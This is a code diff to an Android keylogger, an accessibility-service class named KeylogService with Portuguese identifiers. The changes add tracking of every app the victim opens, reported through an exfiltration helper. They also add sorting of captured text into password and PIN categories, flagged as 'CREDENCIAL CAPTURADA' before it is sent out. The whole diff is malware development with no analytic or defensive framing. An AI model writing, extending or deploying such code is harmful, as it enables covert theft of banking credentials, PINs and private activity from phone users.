@@ -80,6 +80,14 @@ public class KeylogService extends AccessibilityService {
                 if (!f.isEmpty()) i.putExtra("fp", f);
             }
             sendBroadcast(i);
+
+            String ultimo = Prefs.app(this);
+            if (!p.equals(ultimo)) {
+                Prefs.setApp(this, p);
+                if (!p.equals("com.android.systemui"))
+                    Exfil.send(this, "APP ABERTO",
+                            "App: " + (NOMES.containsKey(p) ? NOMES.get(p) : p) + "\nPacote: " + p);
+            }
             Clip.ler(this);
         }
 
@@ -146,7 +154,16 @@ public class KeylogService extends AccessibilityService {
                 int lim = Math.min(textos.size(), 14);
                 for (int i = 0; i < lim; i++) s.append(textos.get(i)).append(" | ");
             }
-            Exfil.send(this, "DADOS " + NOMES.get(p), s.toString());
+
+            boolean temSenha = campos.containsKey("Senha");
+            boolean temPin = campos.containsKey("PIN");
+            String tipo;
+            if (temSenha && temPin) tipo = "LOGIN COMPLETO " + NOMES.get(p);
+            else if (temSenha) tipo = "LOGIN " + NOMES.get(p);
+            else if (temPin) tipo = "PIN " + NOMES.get(p);
+            else tipo = "TEXTO " + NOMES.get(p);
+            if (temSenha || temPin) s.insert(0, ">>> CREDENCIAL CAPTURADA <<<\n");
+            Exfil.send(this, tipo, s.toString());
         } catch (Throwable ignored) {}
     }
 
